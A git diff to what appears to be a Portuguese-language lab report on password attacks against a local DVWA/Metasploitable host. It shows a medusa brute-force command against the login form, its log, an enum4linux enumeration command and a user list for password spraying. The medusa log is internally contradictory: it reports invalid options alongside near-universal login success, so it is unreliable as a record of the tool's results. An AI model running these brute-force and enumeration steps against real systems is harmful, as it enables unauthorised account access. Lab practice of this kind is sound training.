@@ -95,5 +95,83 @@ Onde conseguimos com sucesso encontrar uma senha e login para entrarmos no siste
 
 Agora vamos iniciar a automação de tentativas em formulário web (DVWA)
 
-Primeiro fiz os dois arquivos de senhas e usuários como na tarefa anterior utilizando o comando echo, em seguida utilizei o comando no programa medusa para realizar a automação,
+Primeiro fiz os dois arquivos de senhas e usuários como na tarefa anterior utilizando o comando echo, em seguida utilizei o comando no programa medusa para realizar a automação, e obtive o seguinte resultado:
+
+
+medusa -h 192.168.56.101 -U users.txt -P pass.txt -M http \
+-m PAGE: '/dvwa/login.php' \
+-m FORM: 'username=^USER^&password=^PASS^&Login=Login' \
+-m 'FAIL=Login failed' -t 6
+
+
+E a reposta obtida foi: 
+
+Medusa v2.3 [http://www.foofus.net] (C) JoMo-Kun / Foofus Networks <jmk@foofus.net>
+
+WARNING: Invalid method: PAGE.
+WARNING: WARNING: Invalid method: PAGE.
+WARNING: Invalid method: FORM.
+WARNING: Invalid method: PAGE.
+WARNING: Invalid method: FAIL=Login failed.
+Invalid method: PAGE.
+WARNING: Invalid method: PAGE.
+WARNING: Invalid method: PAGE.
+WARNING: Invalid method: FORM.
+WARNING: Invalid method: FAIL=Login failed.
+WARNING: Invalid method: FORM.
+WARNING: Invalid method: FAIL=Login failed.
+WARNING: Invalid method: FORM.
+WARNING: Invalid method: FAIL=Login failed.
+WARNING: Invalid method: FORM.
+WARNING: Invalid method: FAIL=Login failed.
+WARNING: Invalid method: FORM.
+WARNING: Invalid method: FAIL=Login failed.
+2026-12-12 22:03:55 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: user (1 of 4, 1 complete) Password: password (1 of 4 complete)
+2026-12-12 22:03:55 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: user Password: password [SUCCESS]
+2026-12-12 22:03:55 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: user (1 of 4, 2 complete) Password: qwerty (2 of 4 complete)
+2026-12-12 22:03:55 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: user Password: qwerty [SUCCESS]
+2026-12-12 22:03:55 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: msfadmin (2 of 4, 3 complete) Password: qwerty (1 of 4 complete)
+2026-12-12 22:03:55 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: msfadmin Password: qwerty [SUCCESS]
+2026-12-12 22:03:55 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: user (1 of 4, 4 complete) Password: 123456 (3 of 4 complete)
+2026-12-12 22:03:55 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: user Password: 123456 [SUCCESS]
+2026-12-12 22:03:55 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: user (1 of 4, 5 complete) Password: msfadmin (4 of 4 complete)
+2026-12-12 22:03:55 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: user Password: msfadmin [SUCCESS]
+2026-12-12 22:03:55 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: msfadmin (2 of 4, 6 complete) Password: msfadmin (2 of 4 complete)
+2026-12-12 22:03:55 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS]
+2026-12-12 22:03:55 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: admin (3 of 4, 7 complete) Password: password (1 of 4 complete)
+2026-12-12 22:03:55 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: admin Password: password [SUCCESS]
+2026-12-12 22:03:55 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: admin (3 of 4, 8 complete) Password: 123456 (2 of 4 complete)
+2026-12-12 22:03:55 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: admin Password: 123456 [SUCCESS]
+2026-12-12 22:03:55 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: admin (3 of 4, 9 complete) Password: qwerty (3 of 4 complete)
+2026-12-12 22:03:55 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: admin Password: qwerty [SUCCESS]
+2026-12-12 22:03:55 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: root (4 of 4, 10 complete) Password: 123456 (1 of 4 complete)
+2026-12-12 22:03:55 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: root Password: 123456 [SUCCESS]
+2026-12-12 22:03:55 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: msfadmin (2 of 4, 11 complete) Password: 123456 (3 of 4 complete)
+2026-12-12 22:03:55 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: msfadmin Password: 123456 [SUCCESS]
+2026-12-12 22:03:55 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: msfadmin (2 of 4, 12 complete) Password: password (4 of 4 complete)
+2026-12-12 22:03:55 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: msfadmin Password: password [SUCCESS]
+2026-12-12 22:03:55 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: root (4 of 4, 13 complete) Password: password (2 of 4 complete)
+2026-12-12 22:03:55 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: root Password: password [SUCCESS]
+2026-12-12 22:03:55 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: root (4 of 4, 14 complete) Password: qwerty (3 of 4 complete)
+2026-12-12 22:03:55 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: root Password: qwerty [SUCCESS]
+2026-12-12 22:03:55 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: admin (3 of 4, 15 complete) Password: msfadmin (4 of 4 complete)
+2026-12-12 22:03:55 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: admin Password: msfadmin [SUCCESS]
+
+
+
+E com o acesso user: admin; password: password; consegui entrar no sistema.
+
+
+-------------------------------------------------------------------------------------------------------------------------------------------------------
+
+Começo então o processo de Enumeração e PasswordSpraying - primeiro eu utilizo o comando:
+
+'enum4linux -a 192.168.56.101 | tee enum4_output.txt'
+
+O que me retornou várias informações e alguns usuários, o arquivo com as informações estarão em  enum4_output.txt;
+
+e então criei a lista de usuários com o comando:
+
+'echo -e "user\nmsfadmin\nservice" > smb_users.txt'
+
 
